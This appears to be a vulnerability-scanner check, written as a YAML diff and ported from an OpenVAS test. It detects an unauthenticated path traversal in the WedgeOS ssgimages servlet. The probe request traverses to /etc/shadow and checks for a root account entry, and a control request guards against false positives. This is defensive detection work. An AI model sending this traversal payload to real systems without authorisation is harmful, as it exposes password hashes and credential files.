@@ -1,0 +1,94 @@
+# Wedge Networks WedgeOS — ssgimages name parameter path traversal
+#
+# The /ssgmanager/ssgimages servlet of WedgeOS 4.0.4 and earlier opens the file named by the name parameter without
+# removing "../" sequences, so system files such as /etc/shadow can be read without authentication.
+#
+# Detection (benign real-exploitation proof, QoD 75): GET /ssgmanager/ssgimages?name=../../../../../etc/shadow
+# sent verbatim with tcp_connect (HTTP clients normalise the path); the reply must be HTTP 200 and carry a
+# "root:...:0:" shadow entry at the start of a line. Control: the same traversal through a random absent directory
+# must NOT return it, so blanket responders and honeypots keyed on the file name are not reported. The file body
+# (password hashes) is never put in the finding. Read-only.
+#
+# Ported from OpenVAS/Greenbone NVT 2015/gb_wedgeOS_lfi_07_15.nasl (GPL-2.0-only).
+# Improvement over the NASL: HTTP 200 required, a line-anchored match and an absent-directory control.
+uid: 73ce956c-2a00-41bf-8cb4-14fe688dcc32
+name: "Wedge Networks WedgeOS ssgimages name parameter file disclosure"
+description: |
+  Tests Wedge Networks WedgeOS (4.0.4 and earlier) for the path traversal in the name parameter of
+  /ssgmanager/ssgimages, which opens the named file without removing ../ sequences.
+
+  The feed requests the servlet with a name value of ../ steps leading to /etc/shadow, sent verbatim so the path
+  is not normalised, and requires an HTTP 200 reply carrying a root account entry. The same request through a
+  random absent directory must not return it, so a server that answers every request alike is not reported. Only the
+  presence of the root entry is checked; the file content is not recorded.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [wedgeos, wedge-networks, path-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2015/gb_wedgeOS_lfi_07_15.nasl (GPL-2.0-only)
+  - "https://www.wedgenetworks.com/"
+
+steps:
+  - id: tok
+    action: script
+    code: 'rand_hex(6)'
+    store_as: tok
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {connected: false, banner: ""}
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /ssgmanager/ssgimages?name=../../../../../etc/shadow HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: probe
+
+  - id: probe-check
+    action: script
+    code: |
+      let b = if type_of(probe.banner) == "string" { probe.banner } else { "" };
+      probe.connected == true && ereg("^HTTP/1\\.[01] 200", b) && ereg("(?m)^root:[^\\r\\n]*:0:", b)
+    store_as: hit
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /ssgmanager/ssgimages?name=../../../../../noctis-absent-{{tok}}/etc/shadow HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    condition: "hit"
+    timeout_secs: 10
+    store_as: ctrl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctrl.banner) == "string" { ctrl.banner } else { "" };
+      hit && ctrl.connected == true && !ereg("(?m)^root:[^\\r\\n]*:0:", b)
+    store_as: ok
+
+  - id: report
+    action: match
+    source: ok
+    pattern: "^true$"
+    condition: "ok"
+    on_match:
+      finding:
+        title: "Wedge Networks WedgeOS ssgimages name parameter file disclosure"
+        description: "The name parameter of /ssgmanager/ssgimages was traversed to /etc/shadow and the reply carried a root account entry, while the same request through an absent directory did not: arbitrary files readable by the web service can be disclosed."
+        remediation: "Update WedgeOS to a release that validates the name parameter of the ssgimages servlet, and do not expose the management interface to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /ssgmanager/ssgimages?name=../../../../../etc/shadow returned a root account entry of /etc/shadow; the same request through an absent directory did not"
+      stop: true
